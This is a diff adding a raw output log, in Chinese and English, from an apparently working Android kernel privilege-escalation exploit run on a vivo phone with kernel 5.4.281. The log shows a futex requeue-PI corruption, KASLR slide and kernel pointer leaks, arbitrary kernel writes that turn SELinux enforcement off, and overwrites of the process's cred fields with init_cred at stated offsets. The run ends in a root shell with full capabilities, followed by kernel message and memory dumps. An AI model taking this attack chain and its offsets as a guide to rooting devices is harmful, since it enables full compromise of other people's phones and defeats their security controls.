@@ -1,0 +1,585 @@
+=== v54 tdump start Tue Dec  1 18:29:59     2026 ===
+booted iter=1 (b=)
+booted iter=2 (b=1)
+load iter 1 = 13
+load iter 2 = 19
+load iter 3 = 21
+load iter 4 = 25
+load iter 5 = 27
+load iter 6 = 26
+load iter 7 = 26
+load iter 8 = 24
+load iter 9 = 22
+load iter 10 = 21
+load iter 11 = 19
+load iter 12 = 18
+load iter 13 = 17
+load iter 14 = 16
+load iter 15 = 14
+load iter 16 = 13
+load iter 17 = 12
+load iter 18 = 11
+load iter 19 = 10
+load iter 20 = 10
+LOAD TIMEOUT, go anyway
+../ksu-build/kernelsu_dev.ko: 1 file pushed, 0 skipped. 53.5 MB/s (410592 bytes in 0.007s)
+post_dump.sh: 1 file pushed, 0 skipped. 1.5 MB/s (397 bytes in 0.000s)
+../ksu-build/tdump_dev.ko: 1 file pushed, 0 skipped. 117.6 MB/s (188728 bytes in 0.002s)
+build/kstest: 1 file pushed, 0 skipped. 65.2 MB/s (2139656 bytes in 0.031s)
+-rwxr-xr-x 1 shell shell 2144616 2026-12-01 04:20 /data/local/tmp/absmod
+-rw-rw-rw- 1 shell shell  410592 2026-12-01 18:18 /data/local/tmp/kernelsu_dev.ko
+build/perfips: 1 file pushed, 0 skipped. 61.3 MB/s (2145320 bytes in 0.033s)
+loops=126287872
+/data/local/tmp/ips.txt: 1 file pulled, 0 skipped. 38.3 MB/s (4783477 bytes in 0.119s)
+SLIDE_RESULT: SLIDE 1c96e00000
+S=1c96e00000
+build/prbin: 1 file pushed, 0 skipped. 27.0 MB/s (84432 bytes in 0.003s)
+Tue Dec  1 18:32:48 CST 2026
+[I] futex words C=0x7932c1f000 PI=0x7932c20000 N=0x7932c21000
+[I] ops FW=11 FCMP=12 LOCKPI=6 UNLOCKPI=7 PRIVATE=128
+[*] slide=1c96e00000 target=ffffffdca972d358 fake_lock=ffffffdca972d370
+[+] 之前 sysname hex(前40字节) = 4c696e75780000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362031383a35363a3533204353542032303[M] main 的 comm = [gm36c1]  USEMAIN=1
+[EH] 读 /data/local/tmp/ghost_sen_state 失败 errno=2(No such file or directory)
+[SEN] 上轮状态文件 /data/local/tmp/ghost_sen_state ⇒ senfail=0 (0=干净起步)
+[M1] 观察线程启动 base=4c696e75780000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362031383a35363a3533204353542032303235000000[-] 钉到 CPU6 失败 ⇒ 退而钉到 CPU5
+[W] 我的 comm = [gh36c136c3] (相2 靠它在 /proc/sla 里认出自己)
+[W] lock C ret=0 errno=22
+[W] 进 WAIT_REQUEUE_PI 前实测 prio=120
+[O] lock PI ret=0 errno=0
+[-] 钉到 CPU6 失败 ⇒ 退而钉到 CPU5
+[V] 靶子线程起来了: tid=14021 comm=[gk36c136c5] (它不参与 futex/链走, 只自报 uid)
+[*] 幽灵已成形(EDEADLK); 等 W 的 futex 超时
+[W] WAIT_REQUEUE_PI ret=-1 errno=110
+[SEN] enforce 文件基线原文 = [1]
+[MAC:before] /proc/sla/wlan_stats               stat=FAIL mode=0000 uid=-1 gid=-1 | open=-1 errno=13(Permission denied)
+[MAC:before] /dev/ashmem                        stat=ok mode=0666 uid=0 gid=0 | open=-1 errno=13(Permission denied)
+[MAC:before] /sys/kernel/tracing/tracing_on     stat=ok mode=0666 uid=0 gid=3012 | open=3 errno=0(OPEN-OK)  (信息格, 不计入关卡)
+[MAC:before] /sys/kernel/tracing/buffer_size_kb stat=ok mode=0666 uid=0 gid=3012 | open=3 errno=0(OPEN-OK)  (信息格, 不计入关卡)
+[MAC:before] setxattr(/data/local/tmp/ghost_mac,security.ghost_test) = -1 errno=1(Operation not permitted)
+[SEN] 打之前的 MAC 关卡(应当一格都打不开): 开了 0 格
+[C] 基线 cmdline len=192 = 6c6f675f6275665f6c656e3d324d2072637570646174652e7263755f6578706564697465643d31207263755f6e6f6362733d302d37206b7074693d6f666620636f6e736f6c653d6e756c6c2075736273657269616c5f6e756d6265723d396533626562356220636f6e736f6c652d61743d6e756c6c20636f6e736f6c652d6174636d643d6e756c6c20636f6e736f6c652d6d6f64653d7669766f5f6e6f726d616c5f6d6f646520616e64726f6964626f6f742e756172743d7561727432206669
+[GATE:before] open(/proc/kcore,RDONLY) = -1 errno=2(No such file or directory)
+[GATE:before] open(/sys/kernel/tracing/kprobe_events,RDWR) = -1 errno=13(Permission denied)
+[GATE:before] open(/proc/1/environ,RDONLY) = -1 errno=13(Permission denied)
+[H] 开始 hammer: fake_lock=ffffffdca972d370 prio=119 SHAPE=2 载荷字=17 NPH=7
+[h] #1 相0 即将 punch nice=18 (这行之后没有日志=死在这一发的链走里)
+[G] 载荷: 5 份假 waiter, 起点字 9..49(步长 10), prio 字=起点+8, SHAPE=2
+[HIT] 第 1 发之后 sysname 变了(enforce=1):
+4c696e7501000000000000000000000000000000d8bb2c3dc0ffffff000000000000000058d372a9dcffffffd8bb2c3dc0ffffff000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362031383a35363a35332043[LEAK] sysname 变了: 4c696e7501000000000000000000000000000000d8bb2c3dc0ffffff000000000000000058d372a9dcffffffd8bb2c3dc0ffffff000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362031383a35363a3533204353542032303235000000000000[scan] name+20 = ffffffc03d2cbbd8  <== 候选 S(非镜像)
+[HIT] 泄漏到 S=ffffffc03d2cbbd8 ⇒ 带=[ffffffc03d2cbb90,ffffffc03d2cbd90) 假lock#2=[ffffffc03d2cbb90,ffffffc03d2cbbd8)
+[*] S 已知 ⇒ 进相 1(带内假 lock + 幂等指针写)
+[h] #2 相1 即将 punch nice=19 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相1(形状2:指针写): 目的=ffffffdca9918000 值=ffffffdca9930020 假lock=ffffffc03d2cbc38 prio=119 fops=ffffffc03d2cbcd8
+[SEN] ★ 相1 第 1 发: enforce 原文 [1] → [0] ⇒ **那一字节被写动了**
+[MAC:after] /proc/sla/wlan_stats               stat=ok mode=0644 uid=0 gid=0 | open=7 errno=0(OPEN-OK)
+[MAC:after] /dev/ashmem                        stat=ok mode=0666 uid=0 gid=0 | open=7 errno=0(OPEN-OK)
+[MAC:after] /sys/kernel/tracing/tracing_on     stat=ok mode=0666 uid=0 gid=3012 | open=7 errno=0(OPEN-OK)  (信息格, 不计入关卡)
+[MAC:after] /sys/kernel/tracing/buffer_size_kb stat=ok mode=0666 uid=0 gid=3012 | open=7 errno=0(OPEN-OK)  (信息格, 不计入关卡)
+[MAC:after] setxattr(/data/local/tmp/ghost_mac,security.ghost_test) = -1 errno=1(Operation not permitted)
+[SEN] ★★★ 2 道「只有 SELinux 会拦」的关卡放开 ⇒ **MAC 真的失效了** ★★★
+[SLA] 子进程扫完: err=0 命中=1 task=ffffffbcd9908000 一致=1 K=0000000000000000 Z1=0000000000000000 Z2=0000000000000000 (wait=0)
+[SLA] main task = ffffffbc311bc600 (hits 2 agree 1) USEMAIN=1
+[SLA] + 几何校验通过: |MTASK-TASK| = 0xa874ba00 (同 slab 邻域)
+[SLA] ★★★ W 的 task_struct = ffffffbcd9908000 (1 条记录一致) ⇒ cred 槽 +848 / real_cred 槽 +840
+[SLA] (B) 采信 **算法值** init_cred = ffffffdca973d528 (kallsyms@1293d528 + slide=1c96e00000)
+      窗口众数 0000000000000000(票 0) 只作对照; 二者不同 ⇒ 众数那条是假阳性(它落在 .rodata, 见 analysis §10) ⇒ 按算法值打
+[SEN] ★★★ TASK=ffffffbc311bc600 ⇒ 相3 写 *(task+0x848)=init_cred (判据: W 自己 getuid)
+[h] #3 相3 即将 punch nice=18 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相3(形状2:指针写): 目的=ffffffbc311bce48 值=ffffffdca973d528 假lock=ffffffc03d2cbc38 prio=119 fops=ffffffc03d2cbcd8
+[W] 我这轮自报 tid=14019 getuid()=2000 geteuid()=2000 (seq=3)
+[SEN] 相3(写 task+0x848 = ffffffdca973d528): W 自报 uid=-68 euid=0 (seq 2→3) 预言 uid=-68((task+0x840) 的高 32 位) ⇒ ★★★ 定量命中 ⇒ 槽/值/配对写三者全按几何落地(还差补刀相把 uid 清 0)
+[h] #4 相4 即将 punch nice=19 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相4(形状1:纯零写): 目的=ffffffdca973d52c 值=0000000000000000 假lock=ffffffc03d2cbc38 prio=119 fops=ffffffc03d2cbcd8
+[W] 我这轮自报 tid=14019 getuid()=2000 geteuid()=2000 (seq=4)
+[SEN] 相4(纯零写 *(ffffffdca973d528+4)=0 还原 uid+gid): W 自报 uid=0 euid=0 (seq 3→4) ⇒ ★★★ **主观 cred 已是 init_cred ⇒ uid0 + 全 caps**(还差 real_cred 那一栏)
+[SEN] ★★★ 两发拿到主观 root ⇒ 接着打相5(real_cred)+相6(补刀), 让 /proc 的 real 栏也归 0
+[h] #5 相5 即将 punch nice=18 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相5(形状2:指针写): 目的=ffffffbc311bce40 值=ffffffdca973d528 假lock=ffffffc03d2cbc38 prio=119 fops=ffffffc03d2cbcd8
+[W] 我这轮自报 tid=14019 getuid()=2000 geteuid()=2000 (seq=5)
+[SEN] 相5(写 task+0x840 = ffffffdca973d528): /proc/14019/status Uid=-68,0,0,0 Gid=0,0,0,0 (rc=0) 预言 real=-68 ⇒ ★★★ 客观槽也接上了同一份 cred(再补一发把 uid 擦回 0)
+[h] #6 相6 即将 punch nice=19 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相6(形状1:纯零写): 目的=ffffffdca973d52c 值=0000000000000000 假lock=ffffffc03d2cbc38 prio=119 fops=ffffffc03d2cbcd8
+[W] 我这轮自报 tid=14019 getuid()=2000 geteuid()=2000 (seq=6)
+[SEN] 相6(第二次纯零写 *(ffffffdca973d528+4)=0): W 自报 uid=0 euid=0 | /proc/14019 Uid=0,0,0,0 Gid=0,0,0,0 (rc=0) ⇒ ★★★ W 整个人 = uid0 + gid0 + init_cred 的全 caps
+[SEN] ★★★ 四发全部按预言落地(主观+客观都归位) ⇒ 相7 举证 + 开一条可用的 root 通道
+[V] 我亲自 clone 了两个举证孩子 + 一个会话 shell(tid=14021, shellpid=14034)
+KID 14034
+uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+init-environ: PATH=/product/bin:/apex/com.android.runtime/bin:/apex/com.android.art/bin:/system_ext/bin:/system/bin:/system/xbin:/odm/
+sla-read: OK
+packages.xml: OK
+getenforce: Permissive
+caps: [X] sen 相7(VICTIM+shell): 会话 shell 的孩子 pid=14034 ⇒ 等它(非 tty 时它跑完举证就自己退出)
+CapEff:	0000003fffffffff
+Seccomp:	0
+[POST] sh /data/local/tmp/post_dump.sh
+=== POST DUMP START ===
+Permissive
+5.4.281-qgki-g00caa393cdd5
+absmod td rc=1
+kptr_restrict -> 0 (wrote 1)
+kptr_restrict now = 0
+sections=38 nsyms=105
+undefined symbols: 8
+resolved from kallsyms: 8/8
+calling init_module len=188728 unbound=0
+init_module FAILED: Invalid argument (errno=22)
+--- kmsg tail ---
+
+<3>[  160.217667] [2026-12-01 10:32:54.306351] STM32: stm32_db_get_MCU_info: IRA:0x80 IRB:0x0 IRC:0x0 IRD:0x0 R04:0x2 R05:0x0 reqIbus:0 adapter_ibus:0 ibus[M]:0 ibus[S]:0 reqVbus:0 adapter_vbus:0 vbus:4828 vbat:8848 fg_vbat:8821 vcell1:4408 vcell2:4413 charging:0 enabled:1 dp:0 dm:0 cable_mohm:0 current_down_count:0 current_down_start:0 main_chg_status:0 dchg_status:0 hv_div2_charge_bypass_mode:0 vbat_rb_status:0  i2c_len=46[all=208]
+<3>[  160.217667]  
+<3>[  160.221519] [2026-12-01 10:32:54.310206] STM32: stm32_db_temp_from_voltage: type=2 voltage=0 temp=-333 
+<3>[  160.222224] [bq25790] bq2579x_get_prop_charge_status: bq2579x_get_prop_charge_status:4 --> 4. really_charge_status=1
+<3>[  160.223983] [bq25790] bq2579x_get_prop_charge_status: bq2579x_get_prop_charge_status:4 --> 4. really_charge_status=1
+<3>[  160.224017] BATTERY_CHG: battery_psy_get_prop: usb_online.intval = 1
+<3>[  160.224140] [2026-12-01 10:32:54.312826] STM32: stm32_db_try_to_other_protocol_power: count=131,usb_type=4,plat_usb_type=10,handshake_failed=0,exit=0,battery_status=4
+<3>[  160.224208] [2026-12-01 10:32:54.312853] STM32: stm32_db_chg_monitor_work: AP: time=0s|131 vbat=8814[4406,4408] chg_ic_vbat=8845(Vbat_Nterm=8840) dchg=0 adapter_ibus=0 ibat=-173 isys=0 Tm_board=374 Tbat_con=250 Tbat=342 SOC=100(fg=100) vbus=4810 usb_type=4 chg_ic_status=1 cms_h=0x0 ap_close_mcu=0x0 ap_prevent_usbsel=0x0 dp_dm_ovp=0 vbus_smpl_detect_count=0 usb_enum_complete=1 usb_data_role=0 Tbat_board=366 Tm_bat_con=380 Tusb=322 Tusb1=-333 Tadap=0 Tadapter_con=0 m|s_ibus_miss=0 dchg_disable_vote=DCHG_DISABLE_VOTE_INIT dchg_fcc_vote=USER_FCC_VOTER VIVO_Adapter=5V/2A bypass:NONE adapter_power:0x0 adapter_version:0 adapter_HV_ibus_max:0 adapter_LV_ibus_max:0 adapter_HV_vbus_max:0 adapter_LV_vbus_max:0 mcu_dchg_ic_vendor=QCOM_SMB1396[0], mcu_bin_ver[0x6f], mcu_curr_fw[0x6f] cable_id=unknow_cable[-1 -1] c2c_cableID=0, exit_event=0 usbsel_enable=0 cout_counter=0|0 VFCP=0 Bypass=0[0x0] VCSM=1 BDT=0
+<6>[  160.224692] [CELLULAR_TCP] cellular_tcp_retransmit segs = 1, time = 160
+<3>[  160.498086] [CELLULAR_TCP] get_tcp_sock_iface sk state not valid for skb
+<3>[  161.216148] [2026-12-01 18:32:55.304830]vusb dbg: msm_dwc3_perf_vote_work: in_perf_mode:0, interrupts in last sample:4
+<5>[  161.226263] sd 0:0:0:0: [sda] Synchronizing SCSI cache
+<3>[  161.257540] [bq25790] bq2579x_get_prop_charge_status: bq2579x_get_prop_charge_status:4 --> 4. really_charge_status=1
+<3>[  161.259698] [bq25790] bq2579x_get_prop_charge_status: bq2579x_get_prop_charge_status:4 --> 4. really_charge_status=1
+<3>[  161.259723] [bq25790] bq2579x_calculation_Vreg_termination_voltage: battery_temp=341, cycle_count=373, calculation_Vreg_termination_voltage=8840, i=0, j=2
+<3>[  161.338093] [2026-12-01 10:32:55.426778] STM32: stm32_db_get_MCU_info: IRA:0x80 IRB:0x0 IRC:0x0 IRD:0x0 R04:0x2 R05:0x0 reqIbus:0 adapter_ibus:0 ibus[M]:0 ibus[S]:0 reqVbus:0 adapter_vbus:0 vbus:4806 vbat:8845 fg_vbat:8814 vcell1:4406 vcell2:4408 charging:0 enabled:1 dp:0 dm:0 cable_mohm:0 current_down_count:0 current_down_start:0 main_chg_status:0 dchg_status:0 hv_div2_charge_bypass_mode:0 vbat_rb_status:0  i2c_len=46[all=208]
+<3>[  161.338093]  
+<3>[  161.341947] [2026-12-01 10:32:55.430634] STM32: stm32_db_temp_from_voltage: type=2 voltage=0 temp=-333 
+<3>[  161.342648] [bq25790] bq2579x_get_prop_charge_status: bq2579x_get_prop_charge_status:4 --> 4. really_charge_status=1
+<3>[  161.344672] [bq25790] bq2579x_get_prop_charge_status: bq2579x_get_prop_charge_status:4 --> 4. really_charge_status=1
+<3>[  161.344699] BATTERY_CHG: battery_psy_get_prop: usb_online.intval = 1
+<3>[  161.344719] [2026-12-01 10:32:55.433407] STM32: stm32_db_try_to_other_protocol_power: count=132,usb_type=4,plat_usb_type=10,handshake_failed=0,exit=0,battery_status=4
+<3>[  161.344781] [2026-12-01 10:32:55.433427] STM32: stm32_db_chg_monitor_work: AP: time=0s|132 vbat=8819[4408,4411] chg_ic_vbat=8853(Vbat_Nterm=8840) dchg=0 adapter_ibus=0 ibat=-175 isys=0 Tm_board=374 Tbat_con=250 Tbat=341 SOC=100(fg=100) vbus=4810 usb_type=4 chg_ic_status=1 cms_h=0x0 ap_close_mcu=0x0 ap_prevent_usbsel=0x0 dp_dm_ovp=0 vbus_smpl_detect_count=0 usb_enum_complete=1 usb_data_role=0 Tbat_board=366 Tm_bat_con=380 Tusb=322 Tusb1=-333 Tadap=0 Tadapter_con=0 m|s_ibus_miss=0 dchg_disable_vote=DCHG_DISABLE_VOTE_INIT dchg_fcc_vote=USER_FCC_VOTER VIVO_Adapter=5V/2A bypass:NONE adapter_power:0x0 adapter_version:0 adapter_HV_ibus_max:0 adapter_LV_ibus_max:0 adapter_HV_vbus_max:0 adapter_LV_vbus_max:0 mcu_dchg_ic_vendor=QCOM_SMB1396[0], mcu_bin_ver[0x6f], mcu_curr_fw[0x6f] cable_id=unknow_cable[-1 -1] c2c_cableID=0, exit_event=0 usbsel_enable=0 cout_counter=0|0 VFCP=0 Bypass=0[0x0] VCSM=1 BDT=0
+<3>[  161.914824] [CELLULAR_TCP] get_tcp_sock_iface sk state not valid for skb
+<3>[  161.915110] [CELLULAR_TCP] get_tcp_sock_iface sk state not valid for skb
+<3>[  161.915329] [CELLULAR_TCP] get_tcp_sock_iface sk state not valid for skb
+<3>[  161.915509] [CELLULAR_TCP] get_tcp_sock_iface sk state not valid for skb
+<3>[  161.915719] [CELLULAR_TCP] get_tcp_sock_iface sk state not valid for skb
+<3>[  162.379049] [bq25790] bq2579x_get_prop_charge_status: bq2579x_get_prop_charge_status:4 --> 4. really_charge_status=1
+<3>[  162.381262] [bq25790] bq2579x_get_prop_charge_status: bq2579x_get_prop_charge_status:4 --> 4. really_charge_status=1
+<3>[  162.381287] [bq25790] bq2579x_calculation_Vreg_termination_voltage: battery_temp=341, cycle_count=373, calculation_Vreg_termination_voltage=8840, i=0, j=2
+<3>[  162.429171] [CELLULAR_TCP] get_tcp_sock_iface sk state not valid for skb
+<3>[  162.429361] [CELLULAR_TCP] get_tcp_sock_iface sk state not valid for skb
+<3>[  162.429615] [CELLULAR_TCP] get_tcp_sock_iface sk state not valid for skb
+<3>[  162.429859] [CELLULAR_TCP] get_tcp_sock_iface sk state not valid for skb
+<3>[  162.430071] [CELLULAR_TCP] get_tcp_sock_iface sk state not valid for skb
+<3>[  162.430284] [CELLULAR_TCP] get_tcp_sock_iface sk state not valid for skb
+<3>[  162.430497] [CELLULAR_TCP] get_tcp_sock_iface sk state not valid for skb
+<3>[  162.444409] [CELLULAR_TCP] get_tcp_sock_iface sk state not valid for skb
+<3>[  162.450487] [2026-12-01 10:32:56.539171]cms_v5: cms_get_primary_board_temp: primary board_temp=373
+<3>[  162.458623] [2026-12-01 10:32:56.547305] STM32: stm32_db_get_MCU_info: IRA:0x80 IRB:0x0 IRC:0x0 IRD:0x0 R04:0x2 R05:0x0 reqIbus:0 adapter_ibus:0 ibus[M]:0 ibus[S]:0 reqVbus:0 adapter_vbus:0 vbus:4828 vbat:8853 fg_vbat:8819 vcell1:4408 vcell2:4411 charging:0 enabled:1 dp:0 dm:0 cable_mohm:0 current_down_count:0 current_down_start:0 main_chg_status:0 dchg_status:0 hv_div2_charge_bypass_mode:0 vbat_rb_status:0 start_ic_order[0]:0 start_ic_order[1]:0 enabled_cnt[M]:0 enabled_cnt[S]:0 vin_status[M]:0 vin_status[S]:0 ap_to_mcu_ibat:2006 termination_vbat:9000 termination_ibat:1600 otg_mode:0 dchgIC_i2cRexp[M]:0 dchgIC_i2cRexp[S]:0 dchgIC_i2cWexp[M]:0 dchgIC_i2cWexp[S]:0 UartDpDm_Short_Exp:0 UartRxExp:0 UartRxTimeOutExp:0 AdapterHealthStatus:0x0  i2c_len=76[all=208]
+<3>[  162.458623]  
+<3>[  162.462543] [2026-12-01 10:32:56.551230] STM32: stm32_db_temp_from_voltage: type=2 voltage=0 temp=-333 
+<3>[  162.462572] [2026-12-01 10:32:56.551264]cms_v5: cms_get_parallel_board_temp: parallel board temp channel NULL, use default temp
+<3>[  162.464533] [bq25790] bq2579x_get_prop_charge_status: bq2579x_get_prop_charge_status:4 --> 4. really_charge_status=1
+<3>[  162.466343] [bq25790] bq2579x_get_prop_charge_status: bq2579x_get_prop_charge_status:4 --> 4. really_charge_status=1
+<3>[  162.466371] BATTERY_CHG: battery_psy_get_prop: usb_online.intval = 1
+<3>[  162.466393] [2026-12-01 10:32:56.555081] STM32: stm32_db_try_to_other_protocol_power: count=133,usb_type=4,plat_usb_type=10,handshake_failed=0,exit=0,battery_status=4
+<3>[  162.466459] [2026-12-01 10:32:56.555102] STM32: stm32_db_chg_monitor_work: AP: time=0s|133 vbat=8823[4409,4415] chg_ic_vbat=8854(Vbat_Nterm=8840) dchg=0 adapter_ibus=0 ibat=-167 isys=0 Tm_board=373 Tbat_con=250 Tbat=341 SOC=100(fg=100) vbus=4812 usb_type=4 chg_ic_status=1 cms_h=0x0 ap_close_mcu=0x0 ap_prevent_usbsel=0x0 dp_dm_ovp=0 vbus_smpl_detect_count=0 usb_enum_complete=1 usb_data_role=0 Tbat_board=366 Tm_bat_con=380 Tusb=322 Tusb1=-333 Tadap=0 Tadapter_con=0 m|s_ibus_miss=0 dchg_disable_vote=DCHG_DISABLE_VOTE_INIT dchg_fcc_vote=USER_FCC_VOTER VIVO_Adapter=5V/2A bypass:NONE adapter_power:0x0 adapter_version:0 adapter_HV_ibus_max:0 adapter_LV_ibus_max:0 adapter_HV_vbus_max:0 adapter_LV_vbus_max:0 mcu_dchg_ic_vendor=QCOM_SMB1396[0], mcu_bin_ver[0x6f], mcu_curr_fw[0x6f] cable_id=unknow_cable[-1 -1] c2c_cableID=0, exit_event=0 usbsel_enable=0 cout_counter=0|0 VFCP=0 Bypass=0[0x0] VCSM=1 BDT=0
+<36>[  162.788659] type=1400 audit(1796121176.871:3774): avc:  denied  { search } for  comm="gm36c1" name="sla" dev="proc" ino=4026532408 scontext=u:r:shell:s0 tcontext=u:object_r:qti_proc_sla:s0 tclass=dir permissive=0
+<36>[  162.789746] type=1400 audit(1796121176.871:3775): avc:  denied  { search } for  comm="gm36c1" name="sla" dev="proc" ino=4026532408 scontext=u:r:shell:s0 tcontext=u:object_r:qti_proc_sla:s0 tclass=dir permissive=0
+<36>[  162.790833] type=1400 audit(1796121176.875:3776): avc:  denied  { open } for  comm="gm36c1" path="/dev/ashmem" dev="tmpfs" ino=16447 scontext=u:r:shell:s0 tcontext=u:object_r:ashmem_device:s0 tclass=chr_file permissive=0
+<4>[  162.813587] audit: audit_lost=1792 audit_rate_limit=5 audit_backlog_limit=64
+<3>[  162.813594] audit: rate limit exceeded
+<38>[  162.813629] type=1400 audit(1796121176.899:3777): avc:  denied  { search } for  comm="gm36c1" name="sla" dev="proc" ino=4026532408 scontext=u:r:shell:s0 tcontext=u:object_r:qti_proc_sla:s0 tclass=dir permissive=1
+<38>[  162.813879] type=1400 audit(1796121176.899:3778): avc:  denied  { getattr } for  comm="gm36c1" path="/proc/sla/wlan_stats" dev="proc" ino=4026532415 scontext=u:r:shell:s0 tcontext=u:object_r:qti_proc_sla:s0 tclass=file permissive=1
+<6>[  163.040937] [CELLULAR_TCP] cellular_tcp_retransmit segs = 1, time = 163
+<4>[  163.231253] tdump: no symbol version for module_layout
+<3>[  163.232151] [2026-12-01 18:32:57.320835]vusb dbg: msm_dwc3_perf_vote_work: in_perf_mode:0, interrupts in last sample:168
+
+--- kmsg module lines ---
+<3>[    3.648737] vfcs_reserved_block: vchg_block_symbol_init: start
+<6>[    3.650211] vfcs_reserved_block: vchg_kallsyms_lookup_name: lookup for symbol filp_open
+<4>[    3.650899]  init_module+0x68/0xfd0 [vivo_tfa9874_dlkm]
+<4>[    3.650903]  do_init_module+0x4c/0x204
+<4>[    3.650905]  load_module+0x33e4/0x3854
+<4>[    3.650907]  __arm64_sys_finit_module+0xbc/0xf0
+<6>[    3.651838] vfcs_reserved_block: vchg_kallsyms_lookup_name: lookup for symbol vfs_llseek
+<6>[    3.653494] vfcs_reserved_block: vchg_kallsyms_lookup_name: lookup for symbol kernel_read
+<6>[    3.655109] vfcs_reserved_block: vchg_kallsyms_lookup_name: lookup for symbol kernel_write
+<6>[    3.675500] vfcs_reserved_block: vchg_kallsyms_lookup_name: lookup for symbol filp_close
+<3>[    3.680230] vfcs_reserved_block: vchg_block_symbol_init: success
+<6>[    3.684115] CAM_INFO: CAM-FLASH: cam_flash_init_module: 1297 create vivo torch beg
+<6>[    3.684150] CAM_INFO: CAM-FLASH: cam_flash_init_module: 1331 create vivo torch end
+<6>[    3.751980] CAM_INFO: CAM-SENSOR: cam_sensor_get_sub_module_index: 63 ois-src-master node NULL
+<6>[    3.751984] CAM_INFO: CAM-SENSOR: cam_sensor_get_sub_module_index: 108 camera dtsi definition project_name 2154
+<6>[    3.751985] CAM_INFO: CAM-SENSOR: cam_sensor_get_sub_module_index: 113 camera dtsi definition enable_csid_recovery 0
+<6>[    3.752271] CAM_INFO: CAM-SENSOR: cam_sensor_get_sub_module_index: 63 ois-src-master node NULL
+<6>[    3.752273] CAM_INFO: CAM-SENSOR: cam_sensor_get_sub_module_index: 108 camera dtsi definition project_name 2154
+<6>[    3.752274] CAM_INFO: CAM-SENSOR: cam_sensor_get_sub_module_index: 113 camera dtsi definition enable_csid_recovery 0
+<6>[    3.752425] CAM_INFO: CAM-SENSOR: cam_sensor_get_sub_module_index: 63 ois-src-master node NULL
+<6>[    3.752427] CAM_INFO: CAM-SENSOR: cam_sensor_get_sub_module_index: 108 camera dtsi definition project_name 2154
+<6>[    3.752428] CAM_INFO: CAM-SENSOR: cam_sensor_get_sub_module_index: 113 camera dtsi definition enable_csid_recovery 0
+<6>[    3.752589] CAM_INFO: CAM-SENSOR: cam_sensor_get_sub_module_index: 63 ois-src-master node NULL
+<6>[    3.752591] CAM_INFO: CAM-SENSOR: cam_sensor_get_sub_module_index: 108 camera dtsi definition project_name 2154
+<6>[    3.752593] CAM_INFO: CAM-SENSOR: cam_sensor_get_sub_module_index: 113 camera dtsi definition enable_csid_recovery 0
+<15>[   11.458362] LibBpfLoader: Loading critical for Connectivity (Tethering) ELF object /apex/com.android.tethering/etc/bpf/offload@inprocess.o with license Apache 2.0
+<6>[   12.934793] CAM_INFO: CAM-ICP: cam_icp_mgr_process_dbg_buf: 2648 FW_DBG:CICP_FW_E : HFI  :ELF variant: CACHE-ENABLED:T480:API_V2:USE_CDM_1_1: , API version: 0x2000098 at icphostinterface.c:632 QC_IMAGE_VERSION_STRING=CICP.FW.4.0-00007 OEM_IMAGE_VERSION_STRING=CRM
+<4>[   13.240298] qmi_helpers: disagrees about version of symbol module_layout
+<4>[   13.240874] qmi_helpers: disagrees about version of symbol module_layout
+<4>[   13.434412] ipa_fmwk: disagrees about version of symbol module_layout
+<6>[   13.455349] CAM_INFO: CAM-SENSOR: cam_sensor_match_id: 891 cam_module_id=2
+<4>[   13.464096] qmi_helpers: disagrees about version of symbol module_layout
+<4>[   14.241390] qmi_helpers: disagrees about version of symbol module_layout
+<4>[   14.360068] qmi_helpers: disagrees about version of symbol module_layout
+<6>[   15.006928] core_get_license_status: cmdrsp_license_result.result = 0x15 for module 0x131ff
+<3>[   15.021633] vivo_ktv_module_enable_get() KTV Not Running ,Topology is 0x0.
+<6>[   15.704652] DATARMNETf3298dab6f(): Exiting rmnet SHS module
+<6>[   15.947000] core_get_license_status: cmdrsp_license_result.result = 0x15 for module 0x131ff
+<3>[   15.949563] vivo_ktv_module_enable_get() KTV Not Running ,Topology is 0x0.
+<6>[   15.964935] DATARMNET163e93649e(): Starting rmnet SHS module 9731 
+--- end module lines ---
+-rw-rw-rw- 1 root root 18965 2026-12-01 18:32 /data/local/tdump.txt
+=== TD DUMP ===
+CUR=ffffffbc2d08a300
+0000: 0000000004000028 0000000000000000 0000000000000000 0000000000000000
+0020: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0040: 0000007fffffffff 00000000a23b9000 0000000100000000 0000000000000000
+0060: 0000000000000000 ffffffc03d310000 0040010000000001 0000000000000000
+0080: 0000000000000000 0000000500000001 0000000000000057 00000000fffedc16
+00a0: ffffffbc1cd3c600 0000000500000005 0000007800000001 0000007800000078
+00c0: 0000ff0000000000 ffffffdca8f16f18 0000000000000000 0000000000000000
+00e0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0100: 0000000000100000 0000000000400000 0000000000100000 ffffffbcd9908118
+0120: 0000000000000000 0000000000000000 ffffffbcd9908130 ffffffbc311bc730
+0140: 0000000000000001 00000025d720e151 000000000f2cc79c 0000000c3d9007ce
+0160: 000000000f11098e 0000000000000000 0000000000000000 00000000002edbda
+0180: 000000000000005c 00000000006b5431 0000000000000003 000000000028cdc2
+01a0: 0000000000000000 0000000000000000 0000000000296a02 0000000000000000
+01c0: 00000000001f4426 0000000000347b77 0000000000000000 0000000000000000
+01e0: 0000000000000009 0000000000000000 0000000000000000 0000000000000000
